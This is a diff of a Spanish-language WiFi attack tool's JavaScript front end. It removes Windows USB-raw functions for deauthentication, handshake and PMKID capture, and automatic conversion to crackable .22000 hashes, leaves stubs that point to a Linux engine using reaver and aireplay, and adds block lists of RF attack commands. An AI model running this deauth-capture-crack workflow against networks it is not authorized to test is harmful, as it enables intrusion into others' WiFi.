+  log('[legacy] aicWpsCancel: retirado (flujo Linux-only).', 'warn'); return { success:false, message:'Ruta Windows AIC/USB retirada; usa motor Linux.' };
 };
 
 // ── Motor Linux (WSL2 «uifipill-wps»): WiFi USB real en Linux ─────────────
@@ -5698,20 +5042,7 @@ async function ensureLinuxAntenna() {
 }
 
 window.aicSoftReset = async function () {
-  log('[aic] Intentando recuperación por software (disable/enable PnP, admin/UAC). No garantiza curar -110; si persiste, power-cycle/replug.', 'warn');
-  linuxSetStatus('Recuperando AIC por software (UAC/admin)…');
-  try {
-    const r = await window.__invoke('aic_soft_reset');
-    const msg = (r && r.message) || 'sin respuesta';
-    log('[aic] ' + msg, (r && r.success) ? 'ok' : 'warn');
-    if (r && r.output) log('[aic] ' + String(r.output).trim(), 'muted');
-    linuxSetStatus(msg);
-    return !!(r && r.success);
-  } catch (e) {
-    log('[aic] soft reset error: ' + e, 'error');
-    linuxSetStatus('Error: ' + e);
-    return false;
-  }
+  log('[legacy] aicSoftReset: retirado (flujo Linux-only).', 'warn'); return { success:false, message:'Ruta Windows AIC/USB retirada; usa motor Linux.' };
 };
 
 window.linuxEngineStatus = async function () {
@@ -5865,49 +5196,10 @@ window.linuxReaverAttack = async function () {
 };
 
 window.aicMon = async function () {
-  const out = $('aic-result');
-  const set = (m) => { if (out) out.textContent = m; };
-  const freqs = ((($('aic-mon-freqs') || {}).value) || '').trim() || '2412,2437,5180';
-  const secs = parseInt(($('aic-mon-secs') || {}).value, 10) || 10;
-  const ssid = ((($('aic-ssid') || {}).value) || '').trim();
-  if (window._aicBusy) { set('⚠️ Captura AIC en curso; no se lanza otra en paralelo.'); log('[aic] monitor: _aicBusy', 'warn'); return false; }
-  window._aicCancelRequested = false; // acción manual
-  set('Monitor RX AIC: rebind WinUSB (UAC), captura pasiva, pcap y restauración del vendor. No transmite.');
-  log('[aic] monitor RX: ' + freqs + ' MHz · ' + secs + ' s/canal · acepta el UAC…', 'warn');
-  window._aicBusy = true; // B4: el nuevo botón también reserva la radio
-  try {
-    const r = await window.__invoke('aic_mon_capture', { freqs, seconds: secs, ssid: ssid || null });
-    set(((r && r.success) ? '✅ ' : '⚠️ ') + ((r && r.message) || 'sin mensaje'));
-    log('[aic] ' + ((r && r.message) || 'sin mensaje'), (r && r.success) ? 'ok' : 'warn');
-    if (r && r.hash22000) log('[aic] .22000: ' + r.hash22000, 'info');
-    return !!(r && r.success);
-  } catch (e) {
-    set('❌ ' + e);
-    log('[aic] monitor: ' + e, 'error');
-    return false;
-  } finally {
-    window._aicBusy = false;
-    window._aicLastCaptureEnd = Date.now();
-  }
+  log('[legacy] aicMon: retirado (flujo Linux-only).', 'warn'); return { success:false, message:'Ruta Windows AIC/USB retirada; usa motor Linux.' };
 };
 window.usbRawDeauth = async function () {
-  const bssidInput = $('usbraw-bssid');
-  let bssid = bssidInput && bssidInput.value.trim();
-  if (!bssid) bssid = getSelectedBssid();
-  if (!bssid) { log('[usbraw] Deauth: selecciona un objetivo del escaneo o escribe el BSSID.', 'warn'); return false; }
-  const chan = parseInt(($('usbraw-chan') || {}).value, 10) || (selectedChannel() || 11);
-  const count = parseInt(($('usbraw-deauth-count') || {}).value, 10) || 10;
-  const bx = $('usbraw-bssid'); if (bx && !bx.value) bx.value = bssid;
-  log('[usbraw] Deauth x' + count + ' → ' + bssid + ' canal ' + chan, 'warn');
-  try {
-    const r = await window.usbRawShow(await window.__invoke('usb_raw_deauth', { bssid, channel: chan, count }));
-    log('[usbraw] deauth: ' + r.message, r.success ? 'ok' : 'warn');
-    if (r.success) log('Deauth enviados. El cliente se reconectará → captura el handshake con la captura Npcap (paso B).', 'info');
-    return r.success;
-  } catch (e) {
-    log('[usbraw] deauth: ' + e, 'error');
-    return false;
-  }
+  log('[usb-raw] usbRawDeauth: retirado (flujo Linux-only).', 'warn'); return { success:false, message:'Ruta Windows USB raw retirada; usa motor Linux.' };
 };
 
 // ── Ataque deauth completo en un clic (ciclo con UNA antena) ─────────────
@@ -5919,74 +5211,14 @@ window.usbRawDeauth = async function () {
 // NOTA: mientras el chip está en WinUSB, Npcap NO ve la antena. El deauth dura
 // ~2 s y el restore ~5 s: la ventana de captura es la reconexión posterior.
 window.usbRawAttackCycle = async function () {
-  const bssidInput = $('usbraw-bssid');
-  let bssid = bssidInput && bssidInput.value.trim();
-  if (!bssid) bssid = getSelectedBssid();
-  if (!bssid) { log('[ciclo] Selecciona un objetivo del escaneo.', 'warn'); return false; }
-  const chan = parseInt(($('usbraw-chan') || {}).value, 10) || (selectedChannel() || 11);
-  const count = parseInt(($('usbraw-deauth-count') || {}).value, 10) || 10;
-  const bx = $('usbraw-bssid'); if (bx && !bx.value) bx.value = bssid;
-  const line = $('usbraw-status');
-  const setSt = (t, ok) => { if (line) { line.textContent = 'Chip USB: ' + t; line.className = 'wiz-status' + (ok ? ' ok' : ' warn'); } };
-
-  setAttackRunning(true, 'Ciclo deauth USB en curso…');
-  try {
-    // 1) Estado + init (por si no estaba)
-    log('[ciclo] 1/4 Verificando chip WinUSB…', 'info');
-    const st = await window.__invoke('usb_raw_status');
-    if (!st.success) {
-      log('[ciclo] Chip no accesible: ' + st.message, 'error');
-      setSt('❌ ' + st.message, false);
-      return false;
-    }
-    log('[ciclo] 2/4 Init radio (sin kick) + canal ' + chan + '…', 'info');
-    const ini = await window.__invoke('usb_raw_init', { channel: chan });
-    if (!ini.success) { log('[ciclo] Init falló: ' + ini.message, 'error'); setSt('❌ init', false); return false; }
-    log('[ciclo] 3/4 Deauth x' + count + ' → ' + bssid, 'warn');
-    const de = await window.__invoke('usb_raw_deauth', { bssid, channel: chan, count });
-    log('[ciclo] ' + de.message, de.success ? 'ok' : 'warn');
-    window.usbRawShow(de);
-    if (!de.success) { setSt('⚠️ deauth falló', false); return false; }
-
-    // 2) Aviso claro: AHORA capturar (el handshake llega al aire ya)
-    setSt('✅ deauth enviado — LANZA CAPTURA (paso B) ahora', true);
-    log('[ciclo] 4/4 AHORA: pulsa «Capturar (paso B)» en menos de 5 s — el cliente se está reconectando.', 'warn');
-    log('[ciclo] Cuando acabes, restaura la antena: driver_re/usb_tx/restore_netr28ux.ps1 (admin).', 'info');
-    return true;
-  } catch (e) {
-    log('[ciclo] error: ' + e, 'error');
-    return false;
-  } finally {
-    setAttackRunning(false);
-  }
+  log('[usb-raw] usbRawAttackCycle: retirado (flujo Linux-only).', 'warn'); return { success:false, message:'Ruta Windows USB raw retirada; usa motor Linux.' };
 };
 
 // ── Sniff + Handshake con UNA sola antena (RX por USB crudo) ─────────────
 // El chip WinUSB ahora TAMBIÉN escucha (EP 0x81, port del path RX rt2x00usb).
 // Igual que en Linux (WSL2): deauth y captura con el MISMO chip, sin rebinds.
 window.usbRawSniff = async function (secs) {
-  const s = secs || parseInt(($('usbraw-sniff-secs') || {}).value, 10) || 30;
-  // Regla 8: hereda el canal del AP escaneado (input manual > AP seleccionado).
-  const chan = parseInt(($('usbraw-chan') || {}).value, 10) || selectedChannel() || 11;
-  log('[sniff] Escuchando ' + s + 's en canal ' + chan + ' (RX por USB crudo)…', 'info');
-  const line = $('usbraw-status');
-  if (line) { line.textContent = 'Chip USB: 🎧 init radio (sin kick) + escuchando ' + s + 's…'; }
-  try {
-    // El sniff exige radio ON + canal: init previo SIEMPRE. init_radio no
-    // kickea FIRMWARE(8); si el MCU está muerto devuelve error accionable.
-    const ini = await window.__invoke('usb_raw_init', { channel: chan });
-    if (!ini.success) {
-      log('[sniff] init: ' + ini.message, 'error');
-      if (line) { line.textContent = 'Chip USB: ❌ ' + ini.message; line.className = 'wiz-status warn'; }
-      return null;
-    }
-    const r = await window.usbRawShow(await window.__invoke('usb_raw_sniff', { durationSecs: s, channel: chan }));
-    log('[sniff] ' + r.message, r.success ? 'ok' : 'warn');
-    return r;
-  } catch (e) {
-    log('[sniff] ' + e, 'error');
-    return null;
-  }
+  log('[usb-raw] usbRawSniff: retirado (flujo Linux-only).', 'warn'); return { success:false, message:'Ruta Windows USB raw retirada; usa motor Linux.' };
 };
 
 // ── E0-11: ESCUCHA LARGA SOSTENIDA (≥5 min, cancelable, restore al cierre) ──
@@ -5996,160 +5228,19 @@ window.usbRawSniff = async function (secs) {
 // watchdog secs+30 en el backend. Al cerrar restaura la antena a WiFi normal
 // (checkbox) y lo VERIFICA con detect_adapters — sin éxito simulado (regla 2).
 window.usbRawSniffLong = async function () {
-  const s = parseInt(($('usbraw-long-secs') || {}).value, 10) || 300;
-  const chan = parseInt(($('usbraw-chan') || {}).value, 10) || selectedChannel() || 11;
-  if (s < 60) { log('[escucha-larga] Mínimo 60 s; para la evidencia E0-11 usa ≥300 s (5 min).', 'warn'); return false; }
-  if (!claimAttack('usb_sniff_long')) return false;
-  showProgress(true);
-  updateProgress(2, 'Preparando escucha sostenida…');
-  setAttackRunning(true, `Escucha sostenida ${s}s (canal ${chan}) — ■ Detener cancela`);
-  const line = $('usbraw-status');
-  const setSt = (t, ok) => { if (line) { line.textContent = 'Chip USB: ' + t; line.className = 'wiz-status' + (ok ? ' ok' : ' warn'); } };
-  try {
-    setSt('init radio (sin kick)…', false);
-    const ini = await window.__invoke('usb_raw_init', { channel: chan });
-    if (!ini.success) {
-      log('[escucha-larga] init: ' + ini.message, 'error');
-      setSt('❌ ' + ini.message, false);
-      return false;
-    }
-    setSt(`escuchando 0/${s}s en canal ${chan}…`, false);
-    log(`[escucha-larga] Escuchando ${s}s en canal ${chan} por USB crudo (background, cancelable)…`, 'info');
-    const r = await window.__invoke('usb_raw_sniff_bg', { durationSeconds: s, channel: chan });
-    window.usbRawShow(r);
-    log('[escucha-larga] ' + r.message, r.success ? 'ok' : 'warn');
-    if (r.success) {
-      setSt('✅ ' + r.message, true);
-      const m = (r.output || '').match(/Capturados \d+ frames → (.+\.pcap)/);
-      if (m) {
-        const conv = $('convert-native-pcap');
-        if (conv) conv.value = m[1].trim();
-        log('[escucha-larga] pcap listo para convertir → ' + m[1].trim(), 'ok');
-      }
-    } else {
-      setSt('⚠️ ' + r.message, false);
-    }
-    return r.success;
-  } catch (e) {
-    log('[escucha-larga] ' + e, 'error');
-    setSt('❌ ' + e, false);
-    return false;
-  } finally {
-    if (currentAttackId === 'usb_sniff_long') currentAttackId = null;
-    setAttackRunning(false);
-    const rc = $('usbraw-restore-onclose');
-    if (rc && rc.checked) await window.usbRawRestore();
-  }
+  log('[usb-raw] usbRawSniffLong: retirado (flujo Linux-only).', 'warn'); return { success:false, message:'Ruta Windows USB raw retirada; usa motor Linux.' };
 };
 
 // Restaura la antena a WiFi normal (rebind netr28ux, UAC) y VERIFICA el
 // resultado con detect_adapters en polling (hasta 150 s). Devuelve true solo
 // cuando la antena es visible de nuevo para el stack WiFi.
 window.usbRawRestore = async function () {
-  log('[restore] Restaurando antena a WiFi normal (driver netr28ux — se pedirá UAC)…', 'info');
-  try {
-    const r = await window.__invoke('usb_raw_restore');
-    log('[restore] ' + r.message, r.success ? 'warn' : 'error');
-    if (!r.success) return false;
-    for (let i = 1; i <= 30; i++) {
-      await new Promise(res => setTimeout(res, 5000));
-      try {
-        const d = await window.__invoke('detect_adapters');
-        const hit = (d.adapters || []).find(a =>
-          /3070|RT30/i.test(`${a.chipset_key || ''} ${a.chipset || ''} ${a.name || ''}`));
-        if (hit) {
-          log(`[restore] ✅ Antena visible de nuevo como WiFi: ${hit.name} (${hit.status}) — verificado con detect_adapters`, 'ok');
-          window._usbAlive = false; // ya NO está en WinUSB crudo
-          renderHero();
-          return true;
-        }
-      } catch { /* polling: sigue intentando */ }
-      if (i % 6 === 0) log(`[restore] esperando rebind… ${i * 5}s`, 'info');
-    }
-    log('[restore] ⚠️ La antena NO volvió a aparecer en 150 s (¿UAC rechazado?). Manual: driver_re/usb_tx/restore_netr28ux_run.ps1 como admin.', 'warn');
-    return false;
-  } catch (e) {
-    log('[restore] ' + e, 'error');
-    return false;
-  }
+  log('[usb-raw] usbRawRestore: retirado (flujo Linux-only).', 'warn'); return { success:false, message:'Ruta Windows USB raw retirada; usa motor Linux.' };
 };
 
 // Flujo completo con UNA antena: deauth + captura del handshake del mismo chip.
 window.usbRawHandshake = async function () {
-  const bssidInput = $('usbraw-bssid');
-  let bssid = bssidInput && bssidInput.value.trim();
-  if (!bssid) bssid = getSelectedBssid();
-  if (!bssid) { log('[handshake] Selecciona objetivo del escaneo.', 'warn'); return false; }
-  const chan = parseInt(($('usbraw-chan') || {}).value, 10) || (selectedChannel() || 11);
-  const bx = $('usbraw-bssid'); if (bx && !bx.value) bx.value = bssid;
-  const line = $('usbraw-status');
-  const setSt = (t, ok) => { if (line) { line.textContent = 'Chip USB: ' + t; line.className = 'wiz-status' + (ok ? ' ok' : ' warn'); } };
-  setAttackRunning(true, 'Handshake USB (una antena)…');
-  try {
-    setSt('verificando chip…', false);
-    const st = await window.__invoke('usb_raw_status');
-    if (!st.success) { log('[handshake] ' + st.message, 'error'); setSt('❌ ' + st.message, false); return false; }
-
-    setSt('init radio (sin kick)…', false);
-    const ini = await window.__invoke('usb_raw_init', { channel: chan });
-    if (!ini.success) { log('[handshake] init: ' + ini.message, 'error'); setSt('❌ ' + ini.message, false); return false; }
-
-    // Lanzar sniff EN PARALELO (hilo del binario), luego deauth, luego esperar
-    setSt('lanzando RX en paralelo…', false);
-    const sniffPromise = window.__invoke('usb_raw_sniff', { durationSecs: 25, channel: chan });
-    await new Promise(r => setTimeout(r, 1500)); // RX listo
-
-    setSt('deauth x10…', false);
-    const de = await window.__invoke('usb_raw_deauth', { bssid, channel: chan, count: 10 });
-    log('[handshake] deauth: ' + de.message, de.success ? 'ok' : 'warn');
-
-    setSt('esperando EAPOL (25s)…', true);
-    log('[handshake] Esperando reconexión del cliente — EAPOL llegará por el mismo chip…', 'info');
-    const sn = await sniffPromise;
-    window.usbRawShow(sn);
-    if (sn && sn.success) {
-      // Auto-conversión (decisión 2026-10-01): pcap → .22000 en el mismo flujo,
-      // con el hash prellenado en el crackeador. Sin EAPOL = fallo honesto.
-      const m = (sn.message || '').match(/(?:pcap: |→\s*)(.+\.pcap)/);
-      if (!m) {
-        setSt('⚠️ captura sin ruta de pcap', false);
-        return false;
-      }
-      const pcapPath = m[1];
-      const conv = $('convert-native-pcap'); if (conv) conv.value = pcapPath;
-      setSt('convirtiendo a .22000…', false);
-      log('[handshake] Captura lista. Auto-conversión pcap → .22000…', 'ok');
-      let convOk = false;
-      try {
-        const c = await window.__invoke('pcap_to_22000', { pcapPath });
-        (c.messages || []).forEach(mm => log('[convert] ' + mm, 'info'));
-        if (c.success && c.hash_count > 0) {
-          convOk = true;
-          markMaterialOrigin(c.output_file, bssid, '');
-          const cx = $('crack-hash'); if (cx) cx.value = c.output_file;
-          const ih = $('insp-hash'); if (ih) ih.value = c.output_file;
-          setSt('✅ .22000 listo: ' + c.hash_count + ' hash(es) — pulsa Crackear', true);
-          log('[handshake] Hash listo: ' + c.output_file + ' · siguiente paso: «Crackear» (o Inspeccionar).', 'ok');
-        } else {
-          setSt('⚠️ captura sin PMKID/EAPOL', false);
-          log('[handshake] Sin PMKID/EAPOL: repite — el cliente debe reconectar (deauth) en el canal del AP.', 'warn');
-        }
-      } catch (e) {
-        setSt('⚠️ conversión falló', false);
-        log('[handshake] conversión: ' + e, 'error');
-      }
-      // Honesto: sin hash no hay éxito (el caller puede ignorarlo, pero el
-      // retorno no debe afirmar lo contrario; revisión profunda 2026-12-10).
-      return convOk;
-    }
-    setSt('⚠️ sin EAPOL capturado', false);
-    return false;
-  } catch (e) {
-    log('[handshake] error: ' + e, 'error');
-    return false;
-  } finally {
-    setAttackRunning(false);
-  }
+  log('[usb-raw] usbRawHandshake: retirado (flujo Linux-only).', 'warn'); return { success:false, message:'Ruta Windows USB raw retirada; usa motor Linux.' };
 };
 
 window.doAicWpsScan = async function () {
@@ -6294,10 +5385,18 @@ function installD19InvokeGuard() {
     'chopchop_inject', 'rogue_ap', 'injection_test', 'fakeauth_inject',
     'cafe_latte_attack', 'fragment_inject', 'interactive_inject',
   ]);
+  // Recetas WSL paralelas (wsl.rs): reaver/wash/aireplay van solo por linux_engine.
+  const WSL_LEGACY_RF_COMMANDS = new Set([
+    'wsl_deauth', 'wsl_deauth_stream', 'wsl_wash', 'wsl_pmkid_capture', 'wsl_airodump',
+    'wsl_pmkid_stream', 'wsl_airodump_stream',
+  ]);
   async function guardedInvoke(cmd, args = {}, ...rest) {
     const name = String(cmd || '');
     if (WINDOWS_RF_COMMANDS.has(name) || name.startsWith('usb_raw_') || name.startsWith('aic_')) {
-      throw new Error('[blocked] Ruta Windows retirada: usa el motor Linux.');
+      throw new Error('[blocked] Ruta Windows retirada: usa el motor Linux (linux_*).');
+    }
+    if (WSL_LEGACY_RF_COMMANDS.has(name)) {
+      throw new Error('[blocked] Receta WSL legacy retirada: usa el motor Linux (linux_capture_pcap, linux_wps_scan, linux_reaver, linux_airplay).');
     }
     const a = args || {};
     if (D19_TARGETED_TX_COMMANDS.has(name)) {
@@ -6315,9 +5414,7 @@ function installD19InvokeGuard() {
           : name;
       if (!(await d19ConfirmUntargeted(name, label))) throw new Error('[safety] Bloqueado: acción sin objetivo BSSID válido');
     } else if (name === 'wsl_exec' && d19WslExecLooksTx(a)) {
-      const wt = d19WslExecTarget(a);
-      const authorized = await window.ensureAttackTargetAuthorized(wt);
-      if (!authorized) throw new Error('[safety] Bloqueado: wsl_exec TX sin objetivo BSSID válido');
+      throw new Error('[blocked] wsl_exec con herramientas RF (reaver/bully/aireplay/…) retirado: usa comandos linux_* del motor integrado.');
     }
     return await original.call(this, name, args, ...rest);
   }
@@ -6808,6 +5905,7 @@ window.linuxAirplay = async function (opts) {
 
   window.maybeStartAutoHunt = async function (bssid, ssid, channel) {
     if (!window._autoHunt || !bssid) return false;
+    if (window._simpleStop) return false;
     if (window._simpleOrchestrating) {
       log('[auto-caza] ataque simple en curso; no se lanza bucle Linux para no solapar TX.', 'info');
       return false;
@@ -6815,6 +5913,10 @@ window.linuxAirplay = async function (opts) {
     if (window._hunterActive) return false;
     startHunterAuthorized(bssid, ssid, channel);
     return true;
+  };
+
+  window.captureHandshake = async function () {
+    return window.linuxCaptureTarget();
   };
 
   window._linuxHunterCycle = async function (gen) {
